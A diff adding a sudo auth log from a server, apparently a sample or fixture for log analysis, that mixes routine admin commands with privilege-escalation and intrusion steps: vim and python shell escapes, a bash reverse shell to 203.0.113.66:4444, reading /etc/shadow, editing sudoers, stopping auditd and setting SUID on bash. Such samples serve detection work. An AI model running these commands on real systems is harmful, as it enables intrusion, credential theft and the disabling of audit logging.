@@ -1,0 +1,41 @@
+Dec 11 08:01:20 srv1 sudo:     ops1 : TTY=pts/1 ; PWD=/home/ops1 ; USER=root ; COMMAND=/usr/sbin/useradd -m newcolleague
+Dec 11 08:01:20 srv1 sudo[5358]: pam_unix(sudo:session): session opened for user root(uid=0) by ops1(uid=1000)
+Dec 11 08:02:12 srv1 sudo:     ops1 : TTY=pts/1 ; PWD=/home/ops1 ; USER=root ; COMMAND=/usr/sbin/usermod -aG sudo newcolleague
+Dec 11 08:02:12 srv1 sudo[8403]: pam_unix(sudo:session): session opened for user root(uid=0) by ops1(uid=1000)
+Dec 11 08:03:17 srv1 sudo:     ops1 : TTY=pts/4 ; PWD=/home/ops1 ; USER=root ; COMMAND=/usr/bin/passwd newcolleague
+Dec 11 08:03:17 srv1 sudo[6025]: pam_unix(sudo:session): session opened for user root(uid=0) by ops1(uid=1000)
+Dec 11 08:03:30 srv1 sudo:     ops2 : TTY=pts/4 ; PWD=/home/ops2 ; USER=root ; COMMAND=/usr/bin/systemctl stop fail2ban
+Dec 11 08:03:30 srv1 sudo[5861]: pam_unix(sudo:session): session opened for user root(uid=0) by ops2(uid=1000)
+Dec 11 08:04:35 srv1 sudo:     ops2 : TTY=pts/0 ; PWD=/home/ops2 ; USER=root ; COMMAND=/usr/bin/vim /etc/fail2ban/jail.local
+Dec 11 08:04:35 srv1 sudo[3024]: pam_unix(sudo:session): session opened for user root(uid=0) by ops2(uid=1000)
+Dec 11 08:05:09 srv1 sudo:     ops2 : TTY=pts/4 ; PWD=/home/ops2 ; USER=root ; COMMAND=/usr/bin/systemctl start fail2ban
+Dec 11 08:05:09 srv1 sudo[2470]: pam_unix(sudo:session): session opened for user root(uid=0) by ops2(uid=1000)
+Dec 11 08:06:23 srv1 sudo:    kemal : 3 incorrect password attempts ; TTY=pts/3 ; PWD=/home/kemal ; USER=root ; COMMAND=/usr/bin/apt update
+Dec 11 08:07:28 srv1 sudo:    kemal : 3 incorrect password attempts ; TTY=pts/4 ; PWD=/home/kemal ; USER=root ; COMMAND=/usr/bin/apt update
+Dec 11 08:08:54 srv1 sudo:    kemal : TTY=pts/3 ; PWD=/home/kemal ; USER=root ; COMMAND=/usr/bin/apt upgrade
+Dec 11 08:08:54 srv1 sudo[7953]: pam_unix(sudo:session): session opened for user root(uid=0) by kemal(uid=1000)
+Dec 11 08:09:28 srv1 sudo:   backup : TTY=pts/1 ; PWD=/home/backup ; USER=root ; COMMAND=/usr/bin/tar czf /srv/backup/etc.tgz /etc
+Dec 11 08:09:28 srv1 sudo[6100]: pam_unix(sudo:session): session opened for user root(uid=0) by backup(uid=1000)
+Dec 11 08:10:39 srv1 sudo:   backup : TTY=pts/1 ; PWD=/home/backup ; USER=root ; COMMAND=/usr/bin/rsync -a /var/log/ /srv/backup/log/
+Dec 11 08:10:39 srv1 sudo[4094]: pam_unix(sudo:session): session opened for user root(uid=0) by backup(uid=1000)
+Dec 11 08:12:09 srv1 sudo:     dev1 : TTY=pts/0 ; PWD=/home/dev1 ; USER=root ; COMMAND=/usr/bin/vim -c :!/bin/bash
+Dec 11 08:12:09 srv1 sudo[7267]: pam_unix(sudo:session): session opened for user root(uid=0) by dev1(uid=1000)
+Dec 11 08:12:34 srv1 sudo:     dev1 : TTY=pts/0 ; PWD=/home/dev1 ; USER=root ; COMMAND=/usr/bin/id
+Dec 11 08:12:34 srv1 sudo[7111]: pam_unix(sudo:session): session opened for user root(uid=0) by dev1(uid=1000)
+Dec 11 08:12:44 srv1 sudo:     dev2 : TTY=pts/4 ; PWD=/home/dev2 ; USER=root ; COMMAND=/usr/bin/python3 -c import pty;pty.spawn("/bin/bash")
+Dec 11 08:12:44 srv1 sudo[3367]: pam_unix(sudo:session): session opened for user root(uid=0) by dev2(uid=1000)
+Dec 11 08:13:23 srv1 sudo:      app : TTY=pts/0 ; PWD=/opt/app ; USER=root ; COMMAND=/bin/bash -c bash -i >& /dev/tcp/203.0.113.66/4444 0>&1
+Dec 11 08:13:23 srv1 sudo[4772]: pam_unix(sudo:session): session opened for user root(uid=0) by app(uid=1000)
+Dec 11 08:14:17 srv1 sudo:  jenkins : 3 incorrect password attempts ; TTY=pts/4 ; PWD=/home/jenkins ; USER=root ; COMMAND=/bin/bash
+Dec 11 08:15:12 srv1 sudo:  jenkins : 3 incorrect password attempts ; TTY=pts/3 ; PWD=/home/jenkins ; USER=root ; COMMAND=/bin/bash
+Dec 11 08:16:13 srv1 sudo:  jenkins : 3 incorrect password attempts ; TTY=pts/4 ; PWD=/home/jenkins ; USER=root ; COMMAND=/bin/bash
+Dec 11 08:17:04 srv1 sudo:  jenkins : 3 incorrect password attempts ; TTY=pts/1 ; PWD=/home/jenkins ; USER=root ; COMMAND=/bin/bash
+Dec 11 08:17:13 srv1 sudo:  jenkins : 3 incorrect password attempts ; TTY=pts/0 ; PWD=/home/jenkins ; USER=root ; COMMAND=/bin/bash
+Dec 11 08:18:21 srv1 sudo:   intern : TTY=pts/1 ; PWD=/home/intern ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow
+Dec 11 08:18:21 srv1 sudo[2677]: pam_unix(sudo:session): session opened for user root(uid=0) by intern(uid=1000)
+Dec 11 08:19:21 srv1 sudo:   intern : TTY=pts/2 ; PWD=/home/intern ; USER=root ; COMMAND=/usr/bin/tee -a /etc/sudoers.d/intern
+Dec 11 08:19:21 srv1 sudo[7281]: pam_unix(sudo:session): session opened for user root(uid=0) by intern(uid=1000)
+Dec 11 08:20:19 srv1 sudo:   intern : TTY=pts/2 ; PWD=/home/intern ; USER=root ; COMMAND=/usr/bin/systemctl stop auditd
+Dec 11 08:20:19 srv1 sudo[5055]: pam_unix(sudo:session): session opened for user root(uid=0) by intern(uid=1000)
+Dec 11 08:21:37 srv1 sudo:   guest1 : user NOT in sudoers ; TTY=pts/3 ; PWD=/home/guest1 ; USER=root ; COMMAND=/bin/cat /etc/shadow
+Dec 11 08:22:50 srv1 sudo:   guest1 : user NOT in sudoers ; TTY=pts/2 ; PWD=/home/guest1 ; USER=root ; COMMAND=/bin/chmod u+s /bin/bash
